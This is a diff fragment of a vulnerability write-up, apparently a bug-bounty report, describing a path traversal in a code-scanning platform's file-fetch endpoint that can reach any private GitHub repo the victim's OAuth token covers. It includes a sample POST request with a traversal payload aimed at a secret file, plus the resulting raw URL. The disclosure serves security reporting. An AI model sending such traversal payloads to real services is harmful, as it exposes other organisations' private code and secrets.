@@ -101,14 +101,14 @@ File-fetch endpoint accepts `path` not validated for traversal. Platform uses
 victim org's GitHub OAuth → access to all authorized repos, not just imported
 ones → traversal in `path` reaches any private repo accessible by token.
 
-```
+```http
 POST /org/[ORG_ID]/project/[PROJECT_ID]/sast-issues/[ISSUE_ID]/file
 {"path": "../../secret/main/secret.txt"}
 ```
 
 `path` incorporated into GitHub raw URL without sanitization:
 
-```
+```text
 # Intended: https://raw.githubusercontent.com/{user}/{imported-repo}/{branch}/{path}
 # With traversal "../../secret-repo/main/secret.txt":
 # → https://raw.githubusercontent.com/{user}/secret-repo/main/secret.txt
